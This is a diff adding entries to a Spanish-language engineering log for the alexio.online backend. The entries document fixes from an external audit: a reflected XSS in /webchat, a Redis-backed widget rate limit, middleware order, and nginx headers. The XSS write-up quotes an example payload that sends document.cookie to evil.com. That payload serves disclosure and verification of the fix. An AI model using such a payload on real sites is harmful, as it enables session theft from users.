@@ -14424,3 +14424,168 @@ debería devolver los 4 headers nuevos -- mismo método de verificación ya
 usado en las secciones 63/105 para confirmar que este servicio (Blueprint,
 no creado a mano) sincroniza `headers:` en cada deploy sin intervención
 manual en el dashboard de Render.
+
+### ✅ CERRADO -- confirmado en vivo el mismo día
+
+```
+$ curl -sI https://alexio.online/ | grep -iE "strict-transport|x-frame|referrer-policy|permissions-policy"
+x-frame-options: SAMEORIGIN
+permissions-policy: camera=(), geolocation=(), payment=(), microphone=(self)
+referrer-policy: strict-origin-when-cross-origin
+strict-transport-security: max-age=31536000; includeSubDomains
+```
+Los 4 headers ya están activos en producción real. Sin pendiente.
+
+---
+
+## 130. SEGUNDA TANDA DE HALLAZGOS DE AUDITORÍA EXTERNA (CODEX) -- XSS REFLEJADO REAL EN `/webchat`, RATE LIMIT DEL WIDGET DISTRIBUIDO A REDIS, ORDEN DE MIDDLEWARE, Y ARTEFACTOS SUELTOS (5 septiembre 2026)
+
+El dueño pegó un segundo informe externo (Codex), esta vez sobre el
+backend/arquitectura (no solo headers HTTP como la sección 129). A
+diferencia de auditorías anteriores con hallazgos ya desactualizados
+(sección 12, "el informe describía código de antes del fix"), **este
+resultó real y vigente** -- cada hallazgo se confirmó contra el código
+actual antes de tocar nada, mismo criterio de siempre.
+
+### 🔴 [ALTO] XSS reflejado real en `GET /webchat` -- CORREGIDO
+
+`server/routes/webchatRoutes.js`'s `/webchat` (la página standalone del
+widget embebible, para sitios que prefieren un iframe en vez del
+`<script>` normal) interpolaba `tenant`/`instance`/`color` de
+`req.query` **directo** en atributos HTML, sin escapar:
+```js
+data-color="${color || '#6366f1'}"
+```
+Confirmado explotable de verdad: un `?color=x" autofocus
+onfocus="fetch('https://evil.com?c='+document.cookie)` rompía el
+atributo `data-color="..."` e inyectaba un handler de evento arbitrario
+-- XSS reflejado real, no teórico. Agravante: la misma ruta hacía
+`res.setHeader('Content-Security-Policy', "frame-ancestors *")` --
+`setHeader` **reemplaza**, no agrega, así que esta respuesta puntual
+perdía por completo el `script-src` real que pone Helmet globalmente,
+dejando el script inyectado sin ninguna restricción.
+
+**Fix:** cada valor se valida contra un patrón estricto antes de usarse
+(`tenant`/`instance`: `^[a-zA-Z0-9_-]{1,100}$`, `color`: hex de 3-8
+dígitos) -- si no matchea, se descarta y cae a un default seguro (nunca
+se intenta "sanitizar" texto arbitrario, se rechaza el formato
+inesperado directamente). Los valores válidos además se escapan para uso
+en atributo HTML (`&`/`<`/`>`/`"`/`'`). La CSP de esta ruta puntual ahora
+restringe `script-src 'self'` (el único script real que carga esta
+página es `/widget.js`, mismo origen) mientras sigue permitiendo el
+embed desde cualquier sitio externo (`frame-ancestors *`, el propósito
+real de esta página).
+
+### 🔴 [ALTO] Abuso de cuota del widget público -- rate limit movido a Redis (decisión del dueño: solo esta parte, no la allowlist obligatoria)
+
+`POST /api/widget/message` acepta el `tenantId` que manda el propio
+cliente como identidad, y la lista blanca de dominios
+(`webchat_allowed_origins`, sección 62/83) es **opcional** -- si no está
+configurada, cualquiera que copie el snippet público de un tenant puede
+embeberlo en otro sitio y gastar su cuota de mensajes/IA. Presentado el
+hallazgo completo al dueño vía `AskUserQuestion` con 3 opciones (solo
+Redis / Redis + allowlist obligatoria para tenants nuevos / dejarlo como
+está) -- **eligió la opción mínima, sin romper nada**: mover el rate
+limit a Redis, dejando la allowlist opcional tal como está (ya
+documentada como riesgo aceptado en la sección 62, "de bajo impacto
+dado el tamaño actual del negocio").
+
+**Causa real de la parte que sí se corrigió:** el límite de 20 msj/min
+vivía en un `Map` en memoria de **un solo proceso** -- con los 2 workers
+reales de producción (secciones 55/99), alguien podía esquivarlo
+pegándole al otro worker (20 real, no 20 total). Nuevo
+`incrementRateLimitCounter(key, windowMs)` en `redisService.js` (`INCR`
++ `PEXPIRE` en el primer hit, patrón estándar de rate-limit distribuido)
+-- fail-open a propósito si Redis no está disponible (a diferencia de
+`acquireLock()`, que fail-closea en producción: un rate limiter
+degradado es riesgo de abuso, no de plata/datos, no vale tirar 500 a
+usuarios reales por una falla transitoria de Redis).
+
+### 🟡 [MEDIO] `whiteLabelPublicRouter` montado antes de Helmet -- CORREGIDO
+
+Confirmado exacto: `app.use('/', whiteLabelPublicRouter)` en línea 375
+de `index.js`, `app.use(helmet(...))` recién en la línea 379 -- 4 líneas
+después. En Express el orden de middleware importa: cualquier request
+resuelto por ese router (`GET /api/saas/white-label-config`) nunca
+llegaba a Helmet, así que su respuesta salía sin CSP/X-Frame-Options/
+HSTS. Fix: se movió el mount del router a **después** del bloque de
+Helmet -- comportamiento funcional idéntico (confirmado: el router solo
+lee `query`/`headers`, no depende de ningún parser de body que viviera
+entre los dos puntos de montaje), ahora con los headers de seguridad
+aplicados también ahí.
+
+### 🟢 [BAJO] Artefactos grandes de frontend versionados -- CORREGIDO
+
+`client/dist.zip` y `client/dist_alexio.zip` (~9.9 MB cada uno) seguían
+trackeados en git pese a que `.gitignore` ya tiene `*.zip` -- mismo
+patrón exacto que el ya resuelto para `client/dist/` sin zipear
+(sección 2, FIX P0-4): el ignore no destrackea retroactivamente lo que
+ya estaba commiteado. `git rm --cached` en los 2 (quedan intactos en
+disco, solo salen de git de acá en adelante).
+
+### 🟡 Nginx de la migración a VPS (todavía no ejecutada) -- corregido por las dudas
+
+`nginx/nginx.conf` (prep para la migración documentada en
+`scripts_admin/MIGRACION_RENDER_A_VPS.md`, "Mes 6", **confirmado sin
+ejecutar** -- ningún DNS real apunta hoy a `api.alexio.online`/
+`app.alexio.online`, el dominio real sigue siendo `alexio.online` vía
+Render) tenía el bloque de `api.alexio.online` con 3 headers de
+seguridad (`X-Frame-Options`/`X-Content-Type-Options`/HSTS) pero el
+bloque de `app.alexio.online` (Frontend) sin ninguno. **No es un gap
+activo en producción hoy** -- corregido igual (mismos 3 + Referrer-Policy)
+para que no quede el mismo hueco el día que esa migración se ejecute de
+verdad.
+
+### No confirmado / matiz sobre CORS del widget (finding relacionado, no tocado)
+
+Codex también marcó como hallazgo medio que el CORS del widget está
+`intencionalmente` abierto (excluido de la política estricta, refleja
+el `Origin` recibido) -- confirmado real y **deliberado por diseño**
+(necesario para que un `<script>` embebido en el sitio de un tercero
+pueda llamar a la API) -- mismo mecanismo raíz que el hallazgo de arriba
+(sin un token de instalación firmado, la única defensa real es la
+allowlist opcional). No se tocó -- mismo veredicto del dueño de dejar la
+allowlist como está por ahora.
+
+### Verificado (evidencia real)
+
+- `node -c` en los 3 archivos backend tocados. Test suite completo:
+  **44/44**.
+- **Script descartable, servidor Express real montando el router real
+  de `webchatRoutes.js` -- 7/7 checks**: el payload real de XSS
+  (`x" autofocus onfocus="alert(...)`) NO aparece crudo en el HTML de
+  respuesta; un `color`/`tenant` inválido cae al default seguro en vez
+  de reflejarse; un `tenant`/`instance`/`color` VÁLIDO se sigue
+  reflejando normal (confirma que no se rompió el caso legítimo); la
+  CSP de esa ruta ahora tiene `script-src 'self'` y sigue teniendo
+  `frame-ancestors *`.
+- **Mismo script, segunda mitad -- 3/3 checks**: `whiteLabelPublicRouter`
+  montado después de Helmet en un servidor real responde con
+  `X-Frame-Options` y `Content-Security-Policy` presentes (antes,
+  ausentes).
+- **Confirmado con `git ls-files`** que los 2 `.zip` (10.334.190 y
+  10.326.302 bytes reales, coincide con los "~9.9 MB" del informe) ya
+  no están trackeados tras el fix, y con `Test-Path` que siguen
+  existiendo en disco (no se borraron, solo se destrackearon).
+- Boot real del servidor completo (`PROCESS_ROLE=backup`), 2 veces (una
+  después del XSS/reorder, otra después de sumar el rate-limit de
+  Redis): ambas `System Online`, sin errores.
+- **No verificado, honesto**: el comportamiento real de
+  `incrementRateLimitCounter()` contra un Redis real -- este entorno
+  local no tiene `REDIS_URL` configurada (confirmado, `isRedisEnabled:
+  false`), así que solo se pudo confirmar el camino fail-open (nunca
+  bloquea sin Redis, funcionando como se diseñó). El comando Redis en sí
+  (`INCR`+`PEXPIRE` en el primer hit) es el patrón estándar de
+  rate-limiting distribuido, sin lógica adicional que pueda esconder un
+  bug -- confirmar en producción real una vez que el deploy propague.
+
+### Pendiente
+
+1. Confirmar en producción real que el rate limit del widget ahora es
+   compartido entre los 2 workers (mandar >20 requests reales en un
+   minuto contra el endpoint público y confirmar el 429).
+2. Decisión del dueño ya tomada y respetada: la allowlist de dominios
+   del widget sigue opcional -- no es un pendiente técnico, es un riesgo
+   aceptado explícitamente (mismo criterio ya documentado en la sección
+   62).
+3. Commit pendiente de push al cierre de esta sección.
